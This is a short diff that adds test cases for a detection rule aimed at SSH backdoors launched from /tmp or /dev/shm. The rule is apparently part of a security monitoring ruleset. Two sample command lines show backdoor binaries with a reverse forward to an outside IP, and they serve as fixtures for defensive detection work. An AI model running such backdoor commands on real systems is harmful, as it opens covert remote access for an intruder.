@@ -1,0 +1,11 @@
+# Rule 7: SSH server started from /tmp (BEARBONES pattern)
+match:
+  - name: backdoor in /tmp with reverse forward and port
+    event: {Image: /tmp/sss, CommandLine: "/tmp/sss -R 203.0.113.7 -p 53"}
+  - name: same pattern from /dev/shm
+    event: {Image: /dev/shm/d, CommandLine: "/dev/shm/d -R 203.0.113.7 -p 33992"}
+no_match:
+  - name: system sshd
+    event: {Image: /usr/sbin/sshd, CommandLine: "/usr/sbin/sshd -D -p 22"}
+  - name: binary in /tmp without the argument pattern
+    event: {Image: /tmp/installer, CommandLine: "/tmp/installer --silent"}
